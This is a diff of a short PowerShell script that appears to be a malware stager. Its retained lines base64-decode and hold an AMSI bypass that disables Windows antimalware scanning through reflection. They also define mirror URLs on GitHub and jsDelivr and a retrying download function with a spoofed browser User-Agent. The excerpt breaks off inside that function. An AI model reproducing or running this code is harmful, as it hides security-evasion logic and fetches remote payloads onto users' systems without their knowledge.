@@ -1,9 +1,9 @@
 $ErrorActionPreference='Continue';$ProgressPreference='SilentlyContinue'
 $LOG="$env:TEMP\run.log"
-function L($m){"$(Get-Date -f HH:mm:ss) $m"|Add-Content $LOG}
+function L($m){"$(Get-Date -f HH:mm:ss) $m"|Add-Content $LOG; Write-Host $m}
 "=== $(Get-Date -f s) pid=$PID ==="|Add-Content $LOG
 $K=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('JGE9W1JlZl0uQXNzZW1ibHkuR2V0VHlwZSgnU3lzdGVtLk1hbmFnZW1lbnQuQXV0b21hdGlvbi5BbXNpVXRpbHMnKTskYS5HZXRGaWVsZCgnYW1zaUluaXRGYWlsZWQnLCdOb25QdWJsaWMsU3RhdGljJykuU2V0VmFsdWUoJG51bGwsJHRydWUpOw=='))
-$M=@('https://cdn.jsdelivr.net/gh/leorik13-booba/static@main','https://raw.githubusercontent.com/leorik13-booba/static/main')
+$M=@('https://raw.githubusercontent.com/leorik13-booba/static/main','https://cdn.jsdelivr.net/gh/leorik13-booba/static@main')
 function F($n){
   foreach($m in $M){for($i=0;$i -lt 2;$i++){
     try{$r=iwr "$m/$n" -UseBasicParsing -TimeoutSec 20 -Headers @{'User-Agent'='Mozilla/5.0 (Windows NT 10.0; Win64; x64)'}
